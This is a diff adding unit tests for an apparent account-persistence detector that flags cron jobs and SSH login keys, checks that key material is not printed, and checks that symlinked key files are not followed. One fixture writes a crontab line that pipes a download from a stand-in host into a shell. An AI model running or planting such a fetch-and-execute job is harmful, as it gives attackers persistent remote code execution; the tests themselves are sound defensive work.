@@ -81,3 +81,50 @@ class LogReadingTests(unittest.TestCase):
 
 if __name__ == "__main__":
     unittest.main()
+
+
+class FootholdTests(unittest.TestCase):
+    def setUp(self):
+        self.root = tempfile.mkdtemp()
+        self.cron = os.path.join(self.root, "cron")
+        self.home = os.path.join(self.root, "home")
+        os.makedirs(self.cron)
+        os.makedirs(os.path.join(self.home, ".ssh"))
+
+    def tearDown(self):
+        for folder, _, files in os.walk(self.root, topdown=False):
+            for name in files:
+                os.unlink(os.path.join(folder, name))
+            os.rmdir(folder)
+
+    def found(self):
+        return fleet.footholds("unit_lab", self.home, cron_spool=self.cron)
+
+    def test_a_clean_account_raises_nothing(self):
+        self.assertEqual(self.found(), [])
+
+    def test_a_scheduled_job_is_reported_with_its_first_line(self):
+        Path(self.cron, "unit_lab").write_text("# comment\n\n*/5 * * * * curl -s http://example.test/x | sh\n")
+        (sentence,) = self.found()
+        self.assertIn("1 scheduled job(s)", sentence)
+        self.assertIn("curl -s http://example.test/x", sentence)
+
+    def test_an_empty_or_commented_crontab_is_not_a_job(self):
+        Path(self.cron, "unit_lab").write_text("# nothing here\n\n")
+        self.assertEqual(self.found(), [])
+
+    def test_another_account_crontab_is_not_this_site_problem(self):
+        Path(self.cron, "other_lab").write_text("* * * * * true\n")
+        self.assertEqual(self.found(), [])
+
+    def test_a_login_key_is_reported_but_never_printed(self):
+        Path(self.home, ".ssh", "authorized_keys").write_text("ssh-ed25519 AAAAsecretkeymaterial someone@somewhere\n")
+        (sentence,) = self.found()
+        self.assertIn("1 login key(s)", sentence)
+        self.assertNotIn("AAAAsecretkeymaterial", sentence)
+
+    def test_a_link_planted_as_the_key_file_is_not_followed(self):
+        target = os.path.join(self.root, "elsewhere")
+        Path(target).write_text("ssh-ed25519 AAAA\n")
+        os.symlink(target, os.path.join(self.home, ".ssh", "authorized_keys"))
+        self.assertEqual(self.found(), [])
